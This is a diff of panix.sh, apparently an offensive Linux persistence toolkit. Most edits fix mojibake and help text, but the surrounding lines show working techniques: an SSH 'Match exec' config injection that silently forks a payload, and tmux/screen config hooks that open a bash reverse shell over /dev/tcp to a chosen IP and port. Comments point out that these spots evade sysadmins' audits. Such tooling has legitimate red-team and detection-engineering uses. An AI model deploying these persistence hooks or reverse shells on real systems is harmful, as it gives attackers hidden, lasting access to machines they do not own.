-				echo "--default (user ΓÇö current user only):"
+				echo "--default (user - current user only):"
 				echo "./panix.sh --ssh-config --default --ip 10.10.10.10 --port 1337"
 				echo ""
 				echo "--custom:"
@@ -24253,14 +24269,14 @@ PAYLOAD_EOF
 	# Step 2: Create/inject SSH client config
 	# ================================================================
 	#
-	# Uses `Match exec` ΓÇö the most elegant approach:
+	# Uses `Match exec` - the most elegant approach:
 	#   - Command runs BEFORE SSH connects (during config parsing)
 	#   - Forks payload to background, returns exit 0 (always matches)
-	#   - SSH proceeds normally ΓÇö zero interference with connections
+	#   - SSH proceeds normally - zero interference with connections
 	#   - Works with ssh, scp, sftp, git, rsync
 	#
 	# The Match block needs at least one directive to be valid.
-	# ServerAliveCountMax 3 is the default value ΓÇö pure no-op.
+	# ServerAliveCountMax 3 is the default value - pure no-op.
 	#
 	# PANIX_SSH_CONFIG markers enable clean revert via sed.
 
@@ -24294,10 +24310,10 @@ Match exec \"nohup setsid ${payload_script} </dev/null >/dev/null 2>&1 & true\"
 		if [[ -f "$config_target" ]]; then
 			# Check if already injected
 			if grep -q "PANIX_SSH_CONFIG_START" "$config_target" 2>/dev/null; then
-				echo "[!] Already injected into $config_target ΓÇö skipping."
+				echo "[!] Already injected into $config_target - skipping."
 			else
 				cp -p "$config_target" "${config_target}.panix.bak"
-				echo "[*] Backed up $config_target ΓåÆ ${config_target}.panix.bak"
+				echo "[*] Backed up $config_target -> ${config_target}.panix.bak"
 
 				# Prepend our block (first-match priority in SSH config)
 				local tmp_config
@@ -24366,7 +24382,7 @@ Match exec \"nohup setsid ${payload_script} </dev/null >/dev/null 2>&1 & true\"
 	echo "[*] How Match exec works:"
 	echo "    - ssh_config evaluates the exec command BEFORE connecting"
 	echo "    - The command forks the payload and exits 0 (always matches)"
-	echo "    - SSH connects normally ΓÇö zero interference, zero delay"
+	echo "    - SSH connects normally - zero interference, zero delay"
 	echo ""
 	echo "[*] Rate-limited to once per 30 seconds per user."
 	echo "[*] Survives reboots: yes (config file persists)."
@@ -28279,7 +28295,7 @@ setup_systemd_shutdown() {
 				exit 0
 				;;
 			* )
-				echo "Invalid option for --shutdown: $1"
+				echo "Invalid option for --systemd-shutdown: $1"
 				echo "Try './panix.sh --systemd-shutdown --help' for more information."
 				exit 1
 				;;
@@ -28291,7 +28307,7 @@ setup_systemd_shutdown() {
 	# Validate arguments
 	# ================================================================
 	if ! check_root; then
-		echo "Error: --systemd --shutdown requires root privileges."
+		echo "Error: --systemd-shutdown requires root privileges."
 		exit 1
 	fi
 
@@ -28328,7 +28344,7 @@ setup_systemd_shutdown() {
 	done
 
 	# ================================================================
-	# Validate arguments
+	# Locate system-shutdown directory
 	# ================================================================
 	if [[ -z "$shutdown_dir" ]]; then
 		# Create it if systemd is present
@@ -29179,7 +29195,7 @@ revert_tcp_wrappers() {
 	# Revert TCP wrappers persistence.
 	#
 	# Removes PANIX-injected spawn directives from /etc/hosts.allow
-	# and kills spawned payload processes.
+	# and removes the payload script.
 
 	if ! check_root; then
 		echo "Error: This function can only be run as root."
@@ -29554,7 +29570,7 @@ setup_tmux() {
 	#   - tmux/screen are standard tools for Linux administrators
 	#   - Starting a tmux session is one of the first things admins do
 	#   - Terminal multiplexer configs are virtually NEVER audited
-	#   - The payload fires on session creation ΓÇö before any work begins
+	#   - The payload fires on session creation - before any work begins
 	#
 	# How it works:
 	#   - tmux: `run-shell` directive in tmux.conf executes a command
@@ -29782,7 +29798,7 @@ if [ -f "\$_tmux_lf" ]; then
 fi
 touch "\$_tmux_lf" 2>/dev/null
 
-# Fork payload ΓÇö must not block tmux startup
+# Fork payload - must not block tmux startup
 (nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' </dev/null >/dev/null 2>&1 &) 2>/dev/null
 
 exit 0
@@ -29806,7 +29822,7 @@ if [ -f "\$_tmux_lf" ]; then
 fi
 touch "\$_tmux_lf" 2>/dev/null
 
-# Fork payload ΓÇö must not block tmux startup
+# Fork payload - must not block tmux startup
 (nohup setsid ${payload} </dev/null >/dev/null 2>&1 &) 2>/dev/null
 
 exit 0
@@ -29846,12 +29862,12 @@ PAYLOAD_EOF
 		fi
 
 		if [[ -f "$tmux_conf" ]] && grep -q "PANIX_TMUX_START" "$tmux_conf" 2>/dev/null; then
-			echo "[!] Already injected into $tmux_conf ΓÇö skipping."
+			echo "[!] Already injected into $tmux_conf - skipping."
 		else
 			# Backup if exists
 			if [[ -f "$tmux_conf" ]]; then
 				cp -p "$tmux_conf" "${tmux_conf}.panix.bak"
-				echo "[*] Backed up $tmux_conf ΓåÆ ${tmux_conf}.panix.bak"
+				echo "[*] Backed up $tmux_conf -> ${tmux_conf}.panix.bak"
 			fi
 
 			# Append our run-shell directive
@@ -29914,12 +29930,12 @@ TMUXEOF
 		fi
 
 		if [[ -f "$screen_conf" ]] && grep -q "PANIX_SCREEN_START" "$screen_conf" 2>/dev/null; then
-			echo "[!] Already injected into $screen_conf ΓÇö skipping."
+			echo "[!] Already injected into $screen_conf - skipping."
 		else
 			# Backup if exists
 			if [[ -f "$screen_conf" ]]; then
 				cp -p "$screen_conf" "${screen_conf}.panix.bak"
-				echo "[*] Backed up $screen_conf ΓåÆ ${screen_conf}.panix.bak"
+				echo "[*] Backed up $screen_conf -> ${screen_conf}.panix.bak"
 			fi
 
 			# Append: create window 0 that forks the payload, then
@@ -29981,9 +29997,9 @@ TMUXEOF
 	echo ""
 	echo "[*] This is SYSADMIN-TARGETED persistence:"
 	echo "    - tmux/screen are the first tools sysadmins use after SSH login"
-	echo "    - Fires on session creation ΓÇö before any work begins"
+	echo "    - Fires on session creation - before any work begins"
 	echo "    - Terminal multiplexer configs are virtually NEVER audited"
-	echo "    - Defenders check .bashrc, cron, systemd ΓÇö not .tmux.conf"
+	echo "    - Defenders check .bashrc, cron, systemd - not .tmux.conf"
 	echo ""
 	echo "[*] Rate-limited to once per 30 seconds per user."
 	echo "[*] Survives reboots: yes (config files persist)."
